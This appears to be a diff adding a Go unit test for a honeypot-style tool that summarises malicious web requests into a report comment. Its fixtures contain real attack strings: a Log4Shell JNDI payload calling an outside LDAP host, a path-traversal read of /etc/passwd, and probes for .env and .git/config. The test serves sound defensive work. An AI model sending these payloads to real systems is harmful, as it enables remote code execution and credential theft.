@@ -246,3 +246,23 @@ func TestBuildCommentHTTPDecoy(t *testing.T) {
 		}
 	}
 }
+
+func TestBuildCommentWeb(t *testing.T) {
+	req := func(sec int, kind, detail string) store.EventRow {
+		return row("web", kind, sec, func(r *store.EventRow) { r.Detail = detail })
+	}
+	evs := []store.EventRow{
+		req(0, "probe", `GET /.env HTTP/1.1\nUser-Agent: Mozilla/5.0`),
+		req(1, "probe", `GET /.env HTTP/1.1`),
+		req(2, "probe", `GET /.git/config HTTP/1.1`),
+		req(3, "probe", `GET /wp-login.php HTTP/1.1`),
+		req(4, "exploit", `GET /?x=${jndi:ldap://198.51.100.1/a} HTTP/1.1\nUser-Agent: Mozilla/5.0`),
+		req(5, "exploit", `GET /cgi-bin/.%2e/.%2e/etc/passwd HTTP/1.1`),
+	}
+	got := BuildComment(evs, CommentOptions{})
+	want := `Web: 6 malicious requests; probes for 3 sensitive paths: /.env (x2), /.git/config, /wp-login.php; ` +
+		`exploit attempts: Log4Shell, path traversal, system file read; e.g. "GET /?x=${jndi:ldap://198.51.100.1/a} HTTP/1.1".`
+	if !strings.Contains(got, want) {
+		t.Fatalf("comment:\n got %s\nwant …%s", got, want)
+	}
+}
